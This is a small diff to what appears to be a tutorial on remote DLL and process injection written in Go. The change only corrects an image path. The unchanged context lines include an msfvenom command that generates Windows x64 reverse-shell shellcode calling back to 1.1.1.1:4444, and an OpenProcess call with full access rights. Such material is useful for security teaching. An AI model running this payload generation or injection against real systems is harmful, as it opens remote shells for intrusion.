@@ -163,7 +163,7 @@ processHandle = OpenProcess(PROCESS_ALL_ACCESS, FALSE, atoi(argv[1]));
 msfvenom -p windows/x64/shell_reverse_tcp LHOST=1.1.1.1 LPORT=4444 -f c -b "\x00"
 ```  
 
-![](/assets/images/assets/images/go-remote-dll-process-injection/example-1-shellcode.png)  
+![](/assets/images/go-remote-dll-process-injection/example-1-shellcode.png)  
 
 Compile again...  
 
